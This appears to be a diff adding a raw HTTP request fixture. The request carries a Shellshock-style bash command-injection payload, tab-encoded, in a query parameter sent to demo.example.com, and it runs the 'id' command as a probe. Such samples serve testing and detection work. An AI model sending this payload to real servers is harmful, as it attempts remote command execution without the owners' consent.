@@ -1,0 +1,4 @@
+GET /a?q=()%09{%09:;};%09/bin/bash%09-c%09"id" HTTP/1.1
+Host: demo.example.com
+Connection: close
+
